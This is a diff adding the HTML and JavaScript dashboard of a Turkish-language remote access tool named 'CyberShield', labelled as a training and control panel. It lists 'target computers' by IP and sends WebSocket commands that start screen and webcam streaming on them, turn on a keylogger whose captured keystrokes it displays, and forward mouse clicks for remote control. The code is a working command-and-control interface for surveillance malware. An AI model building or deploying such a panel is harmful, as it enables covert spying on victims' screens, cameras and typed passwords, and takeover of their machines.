@@ -1,0 +1,717 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CyberShield Control Panel</title>
+    <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;600;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-primary: #080710;
+            --bg-secondary: rgba(255, 255, 255, 0.05);
+            --border-color: rgba(255, 255, 255, 0.1);
+            --accent-color: #00f0ff;
+            --accent-hover: #00b8d4;
+            --text-primary: #ffffff;
+            --text-secondary: #8e8d9a;
+            --success-color: #00ff66;
+            --danger-color: #ff3366;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            user-select: none;
+        }
+
+        body {
+            font-family: 'Outfit', sans-serif;
+            background-color: var(--bg-primary);
+            color: var(--text-primary);
+            height: 100vh;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(0, 240, 255, 0.05) 0%, transparent 40%),
+                radial-gradient(circle at 90% 80%, rgba(255, 51, 102, 0.05) 0%, transparent 40%);
+        }
+
+        /* Header Styling */
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 15px 30px;
+            background: rgba(255, 255, 255, 0.02);
+            backdrop-filter: blur(10px);
+            border-bottom: 1px solid var(--border-color);
+            z-index: 10;
+        }
+
+        .logo-container {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .logo-icon {
+            width: 32px;
+            height: 32px;
+            background: linear-gradient(135deg, var(--accent-color), #7000ff);
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 800;
+            color: #000;
+            font-size: 18px;
+            box-shadow: 0 0 15px rgba(0, 240, 255, 0.4);
+        }
+
+        h1 {
+            font-size: 20px;
+            font-weight: 800;
+            letter-spacing: 1px;
+            background: linear-gradient(to right, var(--text-primary), var(--accent-color));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .status-badge {
+            background: rgba(0, 255, 102, 0.1);
+            color: var(--success-color);
+            border: 1px solid rgba(0, 255, 102, 0.2);
+            padding: 6px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .status-dot {
+            width: 8px;
+            height: 8px;
+            background-color: var(--success-color);
+            border-radius: 50%;
+            box-shadow: 0 0 8px var(--success-color);
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 0.4; }
+            50% { opacity: 1; }
+            100% { opacity: 0.4; }
+        }
+
+        /* Main Workspace Container */
+        .workspace {
+            display: grid;
+            grid-template-columns: 280px 1fr 340px;
+            flex-grow: 1;
+            overflow: hidden;
+            height: calc(100vh - 65px);
+        }
+
+        /* Panels Shared CSS */
+        .panel {
+            background: rgba(255, 255, 255, 0.01);
+            backdrop-filter: blur(12px);
+            border-right: 1px solid var(--border-color);
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        .panel-header {
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border-color);
+            font-weight: 600;
+            font-size: 14px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            color: var(--text-secondary);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        /* Left Panel - Clients */
+        #clients-panel {
+            min-width: 250px;
+        }
+
+        .client-list {
+            list-style: none;
+            overflow-y: auto;
+            flex-grow: 1;
+            padding: 10px;
+        }
+
+        .client-item {
+            padding: 12px 15px;
+            border-radius: 10px;
+            border: 1px solid transparent;
+            margin-bottom: 8px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+        }
+
+        .client-item:hover {
+            background: rgba(255, 255, 255, 0.03);
+            border-color: rgba(255, 255, 255, 0.05);
+        }
+
+        .client-item.active {
+            background: rgba(0, 240, 255, 0.08);
+            border-color: rgba(0, 240, 255, 0.25);
+            box-shadow: inset 0 0 10px rgba(0, 240, 255, 0.05);
+        }
+
+        .client-id {
+            font-weight: 600;
+            font-size: 14px;
+            color: var(--text-primary);
+        }
+
+        .client-status {
+            font-size: 11px;
+            color: var(--text-secondary);
+        }
+
+        /* Center Panel - Viewer */
+        #viewer-panel {
+            border-right: 1px solid var(--border-color);
+            position: relative;
+        }
+
+        .viewer-controls {
+            display: flex;
+            gap: 10px;
+            padding: 10px 20px;
+            background: rgba(0, 0, 0, 0.2);
+            border-bottom: 1px solid var(--border-color);
+            align-items: center;
+        }
+
+        .btn {
+            background: rgba(255, 255, 255, 0.05);
+            color: var(--text-primary);
+            border: 1px solid var(--border-color);
+            padding: 8px 16px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-family: inherit;
+            font-size: 13px;
+            font-weight: 600;
+            transition: all 0.2s ease;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .btn:hover:not(:disabled) {
+            background: rgba(255, 255, 255, 0.1);
+            border-color: rgba(255, 255, 255, 0.2);
+        }
+
+        .btn.active {
+            background: var(--accent-color);
+            color: #000;
+            border-color: var(--accent-color);
+            box-shadow: 0 0 15px rgba(0, 240, 255, 0.3);
+        }
+
+        .btn.danger.active {
+            background: var(--danger-color);
+            color: #fff;
+            border-color: var(--danger-color);
+            box-shadow: 0 0 15px rgba(255, 51, 102, 0.3);
+        }
+
+        .btn:disabled {
+            opacity: 0.3;
+            cursor: not-allowed;
+        }
+
+        .stream-container {
+            flex-grow: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: #020205;
+            position: relative;
+            overflow: auto;
+            padding: 15px;
+        }
+
+        .stream-canvas-wrapper {
+            position: relative;
+            max-width: 100%;
+            max-height: 100%;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+            border-radius: 8px;
+            overflow: hidden;
+            border: 1px solid rgba(255,255,255,0.05);
+        }
+
+        canvas {
+            display: block;
+            max-width: 100%;
+            height: auto;
+            cursor: crosshair;
+        }
+
+        .placeholder-text {
+            color: var(--text-secondary);
+            font-size: 15px;
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+            align-items: center;
+        }
+
+        /* Right Panel - Keylogger & Logs */
+        #logs-panel {
+            border-right: none;
+        }
+
+        .logger-container {
+            display: flex;
+            flex-direction: column;
+            flex-grow: 1;
+            padding: 15px;
+            gap: 15px;
+            overflow: hidden;
+        }
+
+        .terminal-log {
+            flex-grow: 1;
+            background: rgba(0, 0, 0, 0.3);
+            border: 1px solid var(--border-color);
+            border-radius: 8px;
+            padding: 12px;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 12px;
+            overflow-y: auto;
+            color: #00ff66;
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+        }
+
+        .key-entry {
+            display: flex;
+            gap: 8px;
+        }
+
+        .key-time {
+            color: var(--text-secondary);
+        }
+
+        .key-text {
+            word-break: break-all;
+        }
+
+        /* Control options */
+        .control-toggles {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+            padding: 15px;
+            border-bottom: 1px solid var(--border-color);
+        }
+
+        .toggle-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 13px;
+        }
+
+        .switch {
+            position: relative;
+            display: inline-block;
+            width: 38px;
+            height: 20px;
+        }
+
+        .switch input { 
+            opacity: 0;
+            width: 0;
+            height: 0;
+        }
+
+        .slider {
+            position: absolute;
+            cursor: pointer;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: rgba(255,255,255,0.1);
+            transition: .3s;
+            border-radius: 34px;
+            border: 1px solid var(--border-color);
+        }
+
+        .slider:before {
+            position: absolute;
+            content: "";
+            height: 12px;
+            width: 12px;
+            left: 3px;
+            bottom: 3px;
+            background-color: white;
+            transition: .3s;
+            border-radius: 50%;
+        }
+
+        input:checked + .slider {
+            background-color: var(--accent-color);
+        }
+
+        input:checked + .slider:before {
+            transform: translateX(18px);
+            background-color: #000;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="logo-container">
+            <div class="logo-icon">C</div>
+            <div>
+                <h1>CyberShield</h1>
+                <p style="font-size: 10px; color: var(--text-secondary); letter-spacing: 0.5px;">EĞİTİM & KONTROL PANELİ</p>
+            </div>
+        </div>
+        <div class="status-badge">
+            <div class="status-dot"></div>
+            <span>PANEL AKTİF</span>
+        </div>
+    </header>
+
+    <div class="workspace">
+        <!-- Sol Panel: İstemciler -->
+        <div class="panel" id="clients-panel">
+            <div class="panel-header">Hedef Bilgisayarlar</div>
+            <ul class="client-list" id="client-list">
+                <!-- Javascript ile doldurulacak -->
+            </ul>
+        </div>
+
+        <!-- Orta Panel: Canlı Yayın/Görüntüleme -->
+        <div class="panel" id="viewer-panel">
+            <div class="panel-header">
+                <span id="active-client-title">Seçili İstemci Yok</span>
+                <span style="font-size: 11px; text-transform: none; color: var(--text-secondary);" id="fps-counter"></span>
+            </div>
+            
+            <div class="viewer-controls">
+                <button class="btn" id="btn-screen" disabled>
+                    <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="3" width="20" height="14" rx="2" ry="2"></rect><line x1="8" y1="21" x2="16" y2="21"></line><line x1="12" y1="17" x2="12" y2="21"></line></svg>
+                    Ekran Yayını
+                </button>
+                <button class="btn" id="btn-webcam" disabled>
+                    <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"></path><circle cx="12" cy="13" r="4"></circle></svg>
+                    Webcam Yayını
+                </button>
+                <button class="btn danger" id="btn-control" disabled>
+                    <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"></circle><polygon points="10 8 16 12 10 16 10 8"></polygon></svg>
+                    Uzaktan Kontrol (Kapalı)
+                </button>
+            </div>
+
+            <div class="stream-container">
+                <div class="placeholder-text" id="stream-placeholder">
+                    <svg width="48" height="48" viewBox="0 0 24 24" fill="none" stroke="rgba(255,255,255,0.2)" stroke-width="1.5"><circle cx="12" cy="12" r="10"></circle><line x1="8" y1="12" x2="16" y2="12"></line></svg>
+                    <span>Yayın başlatmak için soldan bir bilgisayar seçin ve yayını açın.</span>
+                </div>
+                <div class="stream-canvas-wrapper" id="canvas-wrapper" style="display: none;">
+                    <canvas id="stream-canvas"></canvas>
+                </div>
+            </div>
+        </div>
+
+        <!-- Sağ Panel: Kontroller & Klavye Kayıtları -->
+        <div class="panel" id="logs-panel">
+            <div class="panel-header">Kontrol Seçenekleri</div>
+            
+            <div class="control-toggles">
+                <div class="toggle-container">
+                    <span>Klavye Dinleyici (Keylogger)</span>
+                    <label class="switch">
+                        <input type="checkbox" id="toggle-keylogger" disabled>
+                        <span class="slider"></span>
+                    </label>
+                </div>
+            </div>
+
+            <div class="panel-header">Klavye Logları</div>
+            <div class="logger-container">
+                <div class="terminal-log" id="key-log">
+                    <!-- Javascript ile klavye logları buraya eklenecek -->
+                </div>
+                <button class="btn" style="width: 100%; justify-content: center;" id="btn-clear-logs">Kayıtları Temizle</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const wsProtocol = window.location.protocol === "https:" ? "wss:" : "ws:";
+        const wsUrl = `${wsProtocol}//${window.location.host}/ws/dashboard`;
+        let socket = new WebSocket(wsUrl);
+
+        let clients = [];
+        let selectedClient = null;
+        let isScreenActive = false;
+        let isWebcamActive = false;
+        let isControlActive = false;
+
+        const canvas = document.getElementById("stream-canvas");
+        const ctx = canvas.getContext("2d");
+
+        // UI DOM elements
+        const clientListEl = document.getElementById("client-list");
+        const activeClientTitleEl = document.getElementById("active-client-title");
+        const btnScreen = document.getElementById("btn-screen");
+        const btnWebcam = document.getElementById("btn-webcam");
+        const btnControl = document.getElementById("btn-control");
+        const toggleKeylogger = document.getElementById("toggle-keylogger");
+        const streamPlaceholder = document.getElementById("stream-placeholder");
+        const canvasWrapper = document.getElementById("canvas-wrapper");
+        const keyLogEl = document.getElementById("key-log");
+        const btnClearLogs = document.getElementById("btn-clear-logs");
+
+        socket.onopen = () => {
+            console.log("[+] Connected to Control Server WebSocket.");
+        };
+
+        socket.onmessage = (event) => {
+            const data = JSON.parse(event.data);
+            
+            if (data.type === "client_list") {
+                clients = data.clients; // list of {id, ip}
+                renderClientList();
+            } else if (data.type === "client_connected") {
+                if (!clients.some(c => c.id === data.client_id)) {
+                    clients.push({ id: data.client_id, ip: data.ip });
+                    renderClientList();
+                }
+            } else if (data.type === "client_disconnected") {
+                clients = clients.filter(c => c.id !== data.client_id);
+                renderClientList();
+                if (selectedClient === data.client_id) {
+                    resetUI();
+                }
+            } else if (data.client_id === selectedClient) {
+                // Handle live stream and data from selected client
+                if (data.type === "screen_frame" && isScreenActive) {
+                    drawFrame(data.image);
+                } else if (data.type === "webcam_frame" && isWebcamActive) {
+                    drawFrame(data.image);
+                } else if (data.type === "keystrokes") {
+                    appendKeys(data.keys);
+                }
+            }
+        };
+
+        function drawFrame(base64Image) {
+            const img = new Image();
+            img.onload = () => {
+                canvas.width = img.width;
+                canvas.height = img.height;
+                ctx.drawImage(img, 0, 0);
+            };
+            img.src = 'data:image/jpeg;base64,' + base64Image;
+        }
+
+        function appendKeys(keysText) {
+            const entry = document.createElement("div");
+            entry.className = "key-entry";
+            
+            const timeSpan = document.createElement("span");
+            timeSpan.className = "key-time";
+            const now = new Date();
+            timeSpan.textContent = `[${now.toLocaleTimeString()}]`;
+            
+            const textSpan = document.createElement("span");
+            textSpan.className = "key-text";
+            textSpan.textContent = keysText;
+            
+            entry.appendChild(timeSpan);
+            entry.appendChild(textSpan);
+            keyLogEl.appendChild(entry);
+            keyLogEl.scrollTop = keyLogEl.scrollHeight;
+        }
+
+        function renderClientList() {
+            clientListEl.innerHTML = "";
+            if (clients.length === 0) {
+                clientListEl.innerHTML = `<li style="padding: 10px; text-align: center; color: var(--text-secondary); font-size: 13px;">Bağlı bilgisayar yok.</li>`;
+                return;
+            }
+
+            clients.forEach(client => {
+                const li = document.createElement("li");
+                li.className = `client-item ${selectedClient === client.id ? 'active' : ''}`;
+                li.innerHTML = `
+                    <span class="client-id">${client.id}</span>
+                    <span class="client-status">IP: ${client.ip}</span>
+                `;
+                li.onclick = () => selectClient(client.id);
+                clientListEl.appendChild(li);
+            });
+        }
+
+        function selectClient(clientId) {
+            selectedClient = clientId;
+            renderClientList();
+            
+            activeClientTitleEl.textContent = clientId;
+            
+            // Enable controls
+            btnScreen.disabled = false;
+            btnWebcam.disabled = false;
+            btnControl.disabled = false;
+            toggleKeylogger.disabled = false;
+            
+            // Reset stream states
+            stopCurrentFeeds();
+        }
+
+        function stopCurrentFeeds() {
+            if (isScreenActive) {
+                sendCommand({ type: "stop_screen" });
+                isScreenActive = false;
+                btnScreen.classList.remove("active");
+            }
+            if (isWebcamActive) {
+                sendCommand({ type: "stop_webcam" });
+                isWebcamActive = false;
+                btnWebcam.classList.remove("active");
+            }
+            
+            streamPlaceholder.style.display = "flex";
+            canvasWrapper.style.display = "none";
+        }
+
+        function resetUI() {
+            selectedClient = null;
+            activeClientTitleEl.textContent = "Seçili İstemci Yok";
+            btnScreen.disabled = true;
+            btnWebcam.disabled = true;
+            btnControl.disabled = true;
+            toggleKeylogger.disabled = true;
+            btnControl.classList.remove("active");
+            btnControl.textContent = "Uzaktan Kontrol (Kapalı)";
+            isControlActive = false;
+            stopCurrentFeeds();
+            renderClientList();
+        }
+
+        function sendCommand(cmd) {
+            if (selectedClient && socket.readyState === WebSocket.OPEN) {
+                socket.send(JSON.stringify({
+                    target_client: selectedClient,
+                    ...cmd
+                }));
+            }
+        }
+
+        // Button Click Handlers
+        btnScreen.onclick = () => {
+            if (isScreenActive) {
+                sendCommand({ type: "stop_screen" });
+                isScreenActive = false;
+                btnScreen.classList.remove("active");
+                streamPlaceholder.style.display = "flex";
+                canvasWrapper.style.display = "none";
+            } else {
+                if (isWebcamActive) {
+                    sendCommand({ type: "stop_webcam" });
+                    isWebcamActive = false;
+                    btnWebcam.classList.remove("active");
+                }
+                sendCommand({ type: "start_screen" });
+                isScreenActive = true;
+                btnScreen.classList.add("active");
+                streamPlaceholder.style.display = "none";
+                canvasWrapper.style.display = "block";
+            }
+        };
+
+        btnWebcam.onclick = () => {
+            if (isWebcamActive) {
+                sendCommand({ type: "stop_webcam" });
+                isWebcamActive = false;
+                btnWebcam.classList.remove("active");
+                streamPlaceholder.style.display = "flex";
+                canvasWrapper.style.display = "none";
+            } else {
+                if (isScreenActive) {
+                    sendCommand({ type: "stop_screen" });
+                    isScreenActive = false;
+                    btnScreen.classList.remove("active");
+                }
+                sendCommand({ type: "start_webcam" });
+                isWebcamActive = true;
+                btnWebcam.classList.add("active");
+                streamPlaceholder.style.display = "none";
+                canvasWrapper.style.display = "block";
+            }
+        };
+
+        btnControl.onclick = () => {
+            isControlActive = !isControlActive;
+            if (isControlActive) {
+                btnControl.classList.add("active");
+                btnControl.textContent = "Uzaktan Kontrol (Açık)";
+            } else {
+                btnControl.classList.remove("active");
+                btnControl.textContent = "Uzaktan Kontrol (Kapalı)";
+            }
+        };
+
+        toggleKeylogger.onchange = (e) => {
+            if (e.target.checked) {
+                sendCommand({ type: "start_keylogger" });
+            } else {
+                sendCommand({ type: "stop_keylogger" });
+            }
+        };
+
+        btnClearLogs.onclick = () => {
+            keyLogEl.innerHTML = "";
+        };
+
+        // Canvas Input/Control forwards
+        canvas.addEventListener("mousedown", (e) => {
+            if (!isControlActive || !isScreenActive) return;
+            const rect = canvas.getBoundingClientRect();
+            const x = (e.clientX - rect.left) / rect.width;
+            const y = (e.clientY - rect.top) / rect.height;
+            
+            sendCommand({
+                type: "mouse_click",
+                x: x,
+                y: y,
+                button: e.button === 0 ? "left" : "right"
+            });
+        });
+
+        // Suppress browser context menu on canvas
+        canvas.addEventListener("contextmenu", (e) => {
+            if (isControlActive && isScreenActive) e.preventDefault();
+        });
+    </script>
+</body>
+</html>
